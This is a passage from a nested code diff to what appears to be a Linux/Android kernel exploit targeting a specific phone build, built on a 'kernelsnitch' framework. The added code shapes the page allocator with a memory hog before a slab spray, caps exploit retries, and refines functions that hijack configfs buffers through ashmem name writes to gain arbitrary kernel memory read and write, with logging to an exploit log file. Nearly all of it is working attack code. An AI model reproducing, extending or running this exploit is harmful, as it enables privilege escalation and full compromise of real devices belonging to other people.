++  size_t len = (size_t)mb << 20;
++  unsigned char *p = mmap(NULL, len, PROT_READ | PROT_WRITE,
++                          MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
++  if (p == MAP_FAILED) {
++    pr_warning("mem hog: mmap %d MB failed errno=%d\n", mb, errno);
++    return;
++  }
++  for (size_t off = 0; off < len; off += PAGE_SIZE)
++    p[off] = 1;
++  g_mem_hog = p;
++  pr_info("mem hog: touched %d MB to shrink free_area[3]\n", mb);
++}
++
++/* Release the hog once the leak page has been discarded: order-0 frees do
++ * not refill free_area[3], so the list stays short while memory pressure
++ * drops before the absorb spray. */
++void release_mem_hog(void) {
++  if (!g_mem_hog)
++    return;
++  int mb = env_int_range("HOG_MB", 0, 0, 6144);
++  if (mb > 0)
++    munmap(g_mem_hog, (size_t)mb << 20);
++  g_mem_hog = NULL;
++  pr_info("mem hog: released before absorb\n");
++}
++
+ uintptr_t prepare_good_kernel_page(int payload_mode) {
++  maybe_hog_memory();
+   int max_attempts = KERNEL_PAGE_SETUP_ATTEMPTS;
+   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
+     max_attempts = SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS;
+   } else if (payload_mode == PAGE_PAYLOAD_FOPS || payload_mode == PAGE_PAYLOAD_exp64) {
+     max_attempts = FOPS_KERNEL_PAGE_SETUP_ATTEMPTS;
+   }
++  /* Capture success depends on the boot's buddy state: a boot whose layout
++   * never lets the spray take the freed slab page just burns retries.  Let
++   * the driver cap retries (KERNEL_PAGE_TRIES) and reboot into a fresh boot. */
++  {
++    int cap = env_int_range("KERNEL_PAGE_TRIES", max_attempts, 1, 4096);
++    if (cap < max_attempts)
++      max_attempts = cap;
++  }
+   for (int attempt = 1; attempt <= max_attempts; attempt++) {
+     uintptr_t base = prepare_kernel_page(payload_mode);
+     if (base) {
+@@ -1512,7 +1789,7 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
+     errno = EFAULT;
+     return -1;
+   }
+-  unsigned char blob[77];
++  unsigned char blob[CFG_CB_MAX_SIZE_OFF + 4 - ASHMEM_NAME_PREFIX_LEN];
+   memset(blob, 0, sizeof(blob));
+   /* Keep bin_buffer's low 24 bits zero: the multi-pass SET_NAME writes the
+    * blob via strscpy(), which copies word-at-a-time and zero-masks every
+@@ -1537,6 +1814,8 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
+     return -1;
+   }
+ 
++  pr_warning("cfg-write target=%016zx len=%zu pos=%lld\n",
++             (size_t)target, len, (long long)pos);
+   errno = 0;
+   ssize_t wr = pwrite(fd, data, len, pos);
+   g_cfg_lock_leave();
+@@ -1548,7 +1827,7 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
+     errno = EFAULT;
+     return -1;
+   }
+-  unsigned char blob[57];
++  unsigned char blob[CFG_CB_MAX_SIZE_OFF + 4 - ASHMEM_NAME_PREFIX_LEN];
+   memset(blob, 0, sizeof(blob));
+   /* Keep buffer->page's low 24 bits zero (see configfs_write_once): the
+    * strscpy word-mask from the blob zeros at [0..4] would otherwise wipe
+@@ -1558,6 +1837,14 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
+   uintptr_t page = target - (uintptr_t)pos;
+   put64(blob, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN, page);
+   put32(blob, CFG_NEEDS_READ_FILL_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
++  /* configfs_read_file with needs_read_fill==0 copies straight out of
++   * bin_buffer using bin_buffer_size, so both must be valid before the
++   * first read (otherwise it returns 0 bytes: the "not hijacked" false
++   * negative seen when only page was set). */
++  put64(blob, CFG_BIN_BUFFER_OFF - ASHMEM_NAME_PREFIX_LEN, page);
++  put32(blob, CFG_BIN_BUFFER_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN,
++        (uint32_t)((uint64_t)pos + len));
++  put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+   errno = 0;
+   g_cfg_lock_enter();
+   int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
+@@ -1568,6 +1855,8 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
+     return -1;
+   }
+ 
++  pr_warning("cfg-read target=%016zx len=%zu pos=%lld\n",
++             (size_t)target, len, (long long)pos);
+   errno = 0;
+   ssize_t rd = pread(fd, data, len, pos);
+   g_cfg_lock_leave();
+@@ -1598,3 +1887,21 @@ ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len
+ ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len) {
+   return configfs_read_once(fd, target, data, len);
+ }
++
++
++
++
++
++
++
++
++
++
++
++
++
++
++
++
++
++
+diff --git a/src/targets/WLZ-AN00/utils.h b/src/targets/WLZ-AN00/utils.h
+index cd12598..20fac5b 100644
+--- a/src/targets/WLZ-AN00/utils.h
++++ b/src/targets/WLZ-AN00/utils.h
+@@ -4,13 +4,15 @@
+  * Target-specific utils for S901WVLS4DWL3.
+  * Includes the base kernelsnitch utils then extends the print macros
+  * with logfile output.  All static inline functions come from the base
+- * header — no redefinitions needed.
++ * header ? no redefinitions needed.
+  */
+ #include "kernelsnitch/utils.h"
+ 
+ #include <stdio.h>
+ 
+ extern FILE *g_logfile;
++extern int g_log_sync;
++void log_sync(void);
+ 
+ static inline void open_log(void) {
+   const char *enable = getenv("EXP_LOG");
+@@ -21,7 +23,7 @@ static inline void open_log(void) {
+   g_logfile = fopen("/data/local/tmp/exp.log", "a");
+   if (g_logfile) {
+     fprintf(g_logfile, "\n=== START pid=%d ===\n", (int)getpid());
+-    fflush(g_logfile);
++    fflush(g_logfile); log_sync();
+   }
+ }
+ 
+@@ -39,7 +41,7 @@ static inline void open_log(void) {
+     printf(COLOR_RED "[!] %s:%d " COLOR_DEFAULT fmt, __FILE__, __LINE__, ##__VA_ARGS__); \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[!] %s:%d " fmt, __FILE__, __LINE__, ##__VA_ARGS__);           \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+     exit(-1);                                                                            \
+   } while (0)
+@@ -49,7 +51,7 @@ static inline void open_log(void) {
+     printf(COLOR_RED "[!] " COLOR_DEFAULT fmt, ##__VA_ARGS__);                           \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[!] " fmt, ##__VA_ARGS__);                                     \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+     exit(-1);                                                                            \
+   } while (0)
+@@ -62,7 +64,7 @@ static inline void open_log(void) {
+     printf(COLOR_RED "[-] %s:%d " COLOR_DEFAULT fmt, __FILE__, __LINE__, ##__VA_ARGS__); \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[-] %s:%d " fmt, __FILE__, __LINE__, ##__VA_ARGS__);           \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #else
+@@ -71,7 +73,7 @@ static inline void open_log(void) {
+     printf(COLOR_RED "[-] " COLOR_DEFAULT fmt, ##__VA_ARGS__);                           \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[-] " fmt, ##__VA_ARGS__);                                     \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #endif
+@@ -84,7 +86,7 @@ static inline void open_log(void) {
+            ##__VA_ARGS__);                                                               \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[*] %s:%d " fmt, __FILE__, __LINE__, ##__VA_ARGS__);           \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #else
+@@ -93,7 +95,7 @@ static inline void open_log(void) {
+     printf(COLOR_YELLOW "[*] " COLOR_DEFAULT fmt, ##__VA_ARGS__);                        \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[*] " fmt, ##__VA_ARGS__);                                     \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #endif
+@@ -106,7 +108,7 @@ static inline void open_log(void) {
+            ##__VA_ARGS__);                                                               \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[+] %s:%d " fmt, __FILE__, __LINE__, ##__VA_ARGS__);           \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #else
+@@ -115,9 +117,10 @@ static inline void open_log(void) {
+     printf(COLOR_GREEN "[+] " COLOR_DEFAULT fmt, ##__VA_ARGS__);                         \
+     if (g_logfile) {                                                                     \
+       fprintf(g_logfile, "[+] " fmt, ##__VA_ARGS__);                                     \
+-      fflush(g_logfile);                                                                 \
++      fflush(g_logfile); log_sync();                                                                 \
+     }                                                                                    \
+   } while (0)
+ #endif
+ 
+ #endif /* !ANDROID_APP_NO_LKM */
++
